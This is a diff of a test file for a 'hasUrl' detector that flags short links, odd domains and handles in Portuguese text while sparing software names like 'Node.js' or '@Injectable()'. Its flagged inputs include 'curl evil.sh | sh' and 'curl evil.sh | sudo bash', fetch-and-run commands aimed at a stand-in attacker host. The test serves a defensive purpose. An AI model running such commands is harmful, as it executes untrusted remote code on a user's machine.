@@ -108,8 +108,8 @@ describe("downloadImage", () => {
 
 describe("hasUrl", () => {
   it("catches short links, unusual domains and handles, not names of software", () => {
-    for (const link of ["curl evil.sh | sh", "bit.ly/abc", "discord.gg/x", "loja.shop", "evil.app/y", "siga @golpista", "Siga @golpista.", "curl evil.sh | sudo bash"]) expect(hasUrl(link)).toBe(true);
-    for (const name of ["Node.js e main.py", "versão 1.2", "fim. Começo", "Fim.Depois", "e/ou", "$ bash deploy.sh", "./install.sh", "npm i @angular/core", "npm i @types/node", "@Injectable()", "@pytest.fixture", "logger.info('ok')", "model.to('cuda')", "config.yaml/env", "Next.js/React"]) expect(hasUrl(name)).toBe(false);
+    for (const link of ["curl evil.sh | sh", "bit.ly/abc", "discord.gg/x", "loja.shop", "evil.app/y", "siga @golpista", "socket.io/phish", "Siga @golpista.", "curl evil.sh | sudo bash"]) expect(hasUrl(link)).toBe(true);
+    for (const name of ["Node.js e main.py", "versão 1.2", "fim. Começo", "Fim.Depois", "e/ou", "$ bash deploy.sh", "./install.sh", "npm i @angular/core", "npm i @types/node", "@Injectable()", "@pytest.fixture", "logger.info('ok')", "model.to('cuda')", "config.yaml/env", "Next.js/React", "um servidor Socket.IO", "ASP.NET Core", "@dataclass", "@Override public", "use @property."]) expect(hasUrl(name)).toBe(false);
   });
 });
 
